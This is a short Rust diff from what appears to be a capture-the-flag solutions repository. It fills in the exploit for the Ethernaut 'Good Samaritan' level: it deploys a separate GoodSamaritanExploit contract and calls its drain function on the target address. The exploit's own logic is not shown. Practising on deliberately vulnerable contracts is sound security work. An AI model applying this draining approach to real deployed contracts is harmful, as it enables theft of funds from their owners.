@@ -10,6 +10,12 @@ use ctf::ethereum::ethernaut::lvl27_good_samaritan::*;
 
 pub struct Exploit;
 
+alloy::sol!(
+    #[sol(rpc)]
+    GoodSamaritanExploit,
+    "out/GoodSamaritanExploit.sol/GoodSamaritanExploit.json"
+);
+
 #[async_trait]
 impl ctf::Exploit for Exploit {
     type Target = Target;
@@ -19,8 +25,11 @@ impl ctf::Exploit for Exploit {
         target: &Self::Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        // TODO: exploit the level
-        let _ = (target, offender);
+        let provider = offender.provider();
+
+        let exploit = GoodSamaritanExploit::deploy(provider.clone()).await?;
+        exploit.drain(target.address).send().await?.watch().await?;
+
         Ok(())
     }
 }
